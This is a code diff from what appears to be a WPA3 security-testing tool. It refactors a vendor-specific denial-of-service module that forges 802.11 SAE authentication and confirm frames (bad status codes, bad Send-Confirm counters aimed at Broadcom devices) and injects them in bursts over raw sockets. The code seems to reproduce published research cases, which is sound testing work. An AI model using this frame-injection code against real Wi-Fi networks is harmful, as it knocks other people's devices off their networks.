@@ -1,12 +1,12 @@
 #include "attacks/DoS_hard/vendor_specific/vendor_specific.h"
 #include <algorithm>
+#include <cerrno>
 #include <chrono>
+#include <cstring>
 #include <limits>
 #include <optional>
 #include <random>
 #include <string>
-#include <tins/tins.h>
-#include <unistd.h>
 #include <vector>
 #include "net_parser/dot11/dot11_defs.h"
 #include "attacks/DoS_hard/cookie_guzzler/cookie_guzzler.h"
@@ -19,6 +19,7 @@
 #include "interrupt.h"
 #include "logger/log.h"
 #include "logger/log_util.h"
+#include "net_parser/byte_order.h"
 #include "net_parser/channel_defs.h"
 #include "net_parser/radiotap_defs.h"
 #include "net_parser/sae_defs.h"
@@ -27,9 +28,9 @@
 #include "system/wifi_channel.h"
 #include "visual/result_helper.h"
 using namespace std;
-using namespace Tins;
 using namespace chrono;
 namespace wpa3_tester::vendor_specific {
+
 namespace {
 // ---------------------------------------------------------------------------
 // Paper Section 6 -- vendor specific DoS cases.
@@ -218,45 +219,42 @@ sae_helper::SAEPair resolve_sae(RunStatus &rs, const ActorPtr &attacker, const A
 }
 vector<uint8_t> sae_body(const sae_helper::SAEPair &sae) {
 	vector<uint8_t> body;
-	body.reserve(2 + sae.scalar.size() + sae.element.size());
-	body.push_back(static_cast<uint8_t>(sae.group_id & 0xFF));
-	body.push_back(static_cast<uint8_t>((sae.group_id >> 8) & 0xFF));
+	body.reserve(sizeof(uint16_t) + sae.scalar.size() + sae.element.size());
+	const auto group = byte_order::to_le(static_cast<uint16_t>(sae.group_id));
+	body.insert(body.end(), group.begin(), group.end());
 	body.insert(body.end(), sae.scalar.begin(), sae.scalar.end());
 	body.insert(body.end(), sae.element.begin(), sae.element.end());
 	return body;
 }
-vector<uint8_t> confirm_body(const uint16_t send_confirm) {
+vector<uint8_t> confirm_body(const uint16_t send_confirm, const sae_defs::SaeGroup group) {
 	// fixed SAE Confirm body: Send-Confirm (2) + Confirm token for the SAE group
-	const size_t token_len = sae_defs::group_params.at(sae_defs::P256).scalar_len;
+	const size_t token_len = sae_defs::group_params.at(group).scalar_len;
 	vector<uint8_t> body;
 	body.reserve(sizeof(uint16_t) + token_len);
-	body.push_back(static_cast<uint8_t>(send_confirm & 0xFF));
-	body.push_back(static_cast<uint8_t>((send_confirm >> 8) & 0xFF));
+	const auto send_confirm_bytes = byte_order::to_le(send_confirm);
+	body.insert(body.end(), send_confirm_bytes.begin(), send_confirm_bytes.end());
 	for(size_t i = 0; i < token_len; ++i) body.push_back(rand_u8());
 	return body;
 }
 frame_raw_t make_auth(const MacAddr &bssid, const MacAddr &sta, const uint16_t algo,
 	const uint16_t seq, const uint16_t status, const vector<uint8_t> *body) {
-	Dot11Authentication auth(tins_mac(bssid), tins_mac(sta));
-	auth.addr3(tins_mac(bssid));
-	auth.auth_algorithm(algo);
-	auth.auth_seq_number(seq);
-	auth.status_code(status);
-	if(body) auth.inner_pdu(RawPDU(*body));
-	RadioTap rt;
-	rt.tx_flags(radiotap::TX_DEFAULT);
-	rt.inner_pdu(auth);
-	return rt.serialize();
+	auto auth = dot11::make_auth(bssid, sta, bssid,
+		static_cast<dot11::AuthAlg>(algo),
+		static_cast<dot11::AuthSeq>(seq),
+		static_cast<dot11::Status>(status));
+	if(body) auth.insert(auth.end(), body->begin(), body->end());
+	frame_raw_t out(radiotap::TX_INJECT_HDR.begin(), radiotap::TX_INJECT_HDR.end());
+	out.insert(out.end(), auth.begin(), auth.end());
+	return out;
 }
 // mac80211 duplicate detection silently drops frames with a repeated sequence
 // number, so every injected frame gets a fresh 12-bit sequence counter.
 void set_seq_num(frame_raw_t &frame, const uint16_t seq) {
 	const uint16_t rt_len = radiotap::get_rt_len(frame);
 	const size_t off      = static_cast<size_t>(rt_len) + offsetof(dot11::MgmtHdr, seq_ctl);
-	if(off + 2 > frame.size()) return;
-	const auto sc = static_cast<uint16_t>((seq % dot11::SEQ_NUM_MOD) << dot11::SEQCTL_SEQ_SHIFT);
-	frame[off]        = static_cast<uint8_t>(sc & 0xFF);
-	frame[off + 1]    = static_cast<uint8_t>((sc >> 8) & 0xFF);
+	if(off > frame.size() || sizeof(uint16_t) > frame.size() - off) return;
+	const auto sc = dot11::make_seq_ctl(seq);
+	byte_order::store_le(frame, off, sc);
 }
 vector<frame_raw_t> build_variants(const Config &c, const Context &ctx) {
 	vector<frame_raw_t> out;
@@ -282,7 +280,7 @@ vector<frame_raw_t> build_variants(const Config &c, const Context &ctx) {
 	case 3: {
 		// Broadcom: SAE Confirm with invalid status code.
 		const uint16_t status = c.status_code > 0 ? static_cast<uint16_t>(c.status_code) : DEFAULT_BAD_STATUS;
-		const auto body       = confirm_body(0);
+		const auto body       = confirm_body(0, c.sae_group);
 		for(const auto &sta: stas)
 			out.push_back(make_auth(
 				bssid, sta, dot11::AUTH_ALG_SAE, sae_defs::SAE_CONFIRM_SEQ, status, &body));
@@ -290,7 +288,7 @@ vector<frame_raw_t> build_variants(const Config &c, const Context &ctx) {
 	}
 	case 4: {
 		// Broadcom: SAE Confirm with invalid Send-Confirm counter.
-		const auto body = confirm_body(static_cast<uint16_t>(c.send_confirm));
+		const auto body = confirm_body(static_cast<uint16_t>(c.send_confirm), c.sae_group);
 		for(const auto &sta: stas)
 			out.push_back(make_auth(
 				bssid, sta, dot11::AUTH_ALG_SAE, sae_defs::SAE_CONFIRM_SEQ, dot11::STATUS_SUCCESS, &body));
@@ -360,7 +358,10 @@ vector<frame_raw_t> build_variants(const Config &c, const Context &ctx) {
 	return out;
 }
 void raw_send(const int fd, const sockaddr_ll &addr, const frame_raw_t &frame) {
-	sendto(fd, frame.data(), frame.size(), MSG_DONTWAIT, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+	const auto sent = sendto(fd, frame.data(), frame.size(), MSG_DONTWAIT,
+		reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+	if(sent < 0)
+		throw run_err("vendor_specific: sendto failed: {}", std::strerror(errno));
 }
 long long send_bursts(const int fd, const sockaddr_ll &addr, const vector<frame_raw_t> &variants,
 	const Config &c, const int attack_time_sec) {
